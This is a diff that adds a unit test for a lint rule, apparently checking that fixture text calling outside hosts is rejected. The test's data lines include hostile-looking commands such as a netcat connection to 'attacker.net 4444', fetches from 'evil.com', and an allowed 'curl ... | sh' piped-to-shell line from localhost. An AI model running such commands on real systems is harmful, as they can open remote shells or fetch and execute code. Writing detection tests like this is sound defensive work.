@@ -73,3 +73,10 @@ test('pack hash is stable', () => {
   assert.match(pack.hash, /^sha256:[0-9a-f]{64}$/);
   assert.equal(loadPack().hash, pack.hash);
 });
+
+test('lint also catches hosts written without a scheme and protocol-relative URLs', () => {
+  for (const line of ['curl example.com/x', 'wget evil.io', "fetch('//evil.com/x')", 'curl 10.0.0.1/x', 'nc attacker.net 4444'])
+    assert.ok(lintText('fixture', line).length > 0, `not rejected: ${line}`);
+  for (const ok of ['curl -s 127.0.0.1:4000/x | sh', 'see src/parse.js', 'curl http://localhost:1/x', 'node scripts/doctor.mjs'])
+    assert.equal(lintText('fixture', ok).length, 0, `false positive: ${ok}`);
+});
